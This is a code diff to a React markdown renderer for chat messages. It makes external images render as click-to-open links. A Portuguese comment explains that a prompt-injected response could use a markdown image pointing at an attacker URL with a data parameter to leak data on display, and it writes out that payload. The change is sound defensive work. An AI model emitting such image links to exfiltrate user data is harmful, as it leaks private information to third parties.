@@ -46,7 +46,22 @@ const components: Components = {
     <th className="border border-default-strong px-2 py-1 text-start font-semibold text-heading" {...props} />
   ),
   td: ({ node: _node, ...props }) => <td className="border border-default-strong px-2 py-1 align-top" {...props} />,
-  img: ({ node: _node, alt, ...props }) => <img className="max-h-60 rounded-base" alt={alt ?? ''} {...props} />,
+  // Imagens externas não são carregadas automaticamente: uma resposta manipulada (prompt injection)
+  // poderia usar ![](https://atacante/?d=...) para vazar dados só de exibir a mensagem.
+  // Em vez da imagem, mostra um link que só abre se o usuário clicar.
+  img: ({ src, alt }) =>
+    typeof src === 'string' && /^https?:\/\//i.test(src) ? (
+      <a
+        href={src}
+        target="_blank"
+        rel="noopener noreferrer"
+        className="font-medium text-[#bed084] underline underline-offset-2 hover:text-[#a9bd6c]"
+      >
+        {alt || 'Ver imagem'}
+      </a>
+    ) : (
+      <span>{alt}</span>
+    ),
 }
 
 export default function MarkdownMessage({ content }: { content: string }) {
